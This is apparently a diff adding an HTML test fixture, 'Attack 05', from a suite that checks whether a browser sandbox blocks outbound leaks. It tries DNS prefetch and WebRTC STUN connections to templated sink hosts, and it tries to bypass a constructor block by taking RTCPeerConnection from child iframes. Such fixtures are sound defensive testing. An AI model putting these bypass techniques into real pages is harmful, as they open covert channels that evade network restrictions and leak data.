@@ -1,0 +1,59 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <title>Attack 05: WebRTC STUN and DNS Prefetch</title>
+    <link rel="dns-prefetch" href="{{SINK_HTTP}}" />
+  </head>
+  <body>
+    <script>
+      (function () {
+        var stunUrl = "{{SINK_STUN}}";
+        var bypasses = [];
+        function tryCtor(label, Ctor) {
+          if (typeof Ctor !== "function") return;
+          bypasses.push(label);
+          try {
+            var pc = new Ctor({ iceServers: [{ urls: stunUrl }] });
+            pc.createDataChannel("probe");
+            pc.createOffer().then(function (offer) {
+              return pc.setLocalDescription(offer);
+            }).catch(function () {});
+          } catch (_) {}
+        }
+
+        // Direct window constructors.
+        tryCtor("window.RTCPeerConnection", window.RTCPeerConnection);
+        tryCtor("window.webkitRTCPeerConnection", window.webkitRTCPeerConnection);
+
+        // Section 9.1 child-frame bypass attempts: contentWindow, contentDocument, window.frames.
+        try {
+          var f = document.createElement("iframe");
+          document.body.appendChild(f);
+          try {
+            if (f.contentWindow) {
+              tryCtor("iframe.contentWindow.RTCPeerConnection", f.contentWindow.RTCPeerConnection);
+              tryCtor("iframe.contentWindow.webkitRTCPeerConnection", f.contentWindow.webkitRTCPeerConnection);
+            }
+          } catch (_) {}
+          try {
+            if (f.contentDocument && f.contentDocument.defaultView) {
+              tryCtor("iframe.contentDocument.defaultView.RTCPeerConnection", f.contentDocument.defaultView.RTCPeerConnection);
+            }
+          } catch (_) {}
+          try {
+            if (window.frames && window.frames[0]) {
+              tryCtor("window.frames[0].RTCPeerConnection", window.frames[0].RTCPeerConnection);
+            }
+          } catch (_) {}
+        } catch (_) {}
+
+        window.__attackResult = {
+          name: "05-webrtc-dns",
+          bypasses: bypasses,
+        };
+        document.documentElement.dataset.attackDone = "1";
+      })();
+    </script>
+  </body>
+</html>
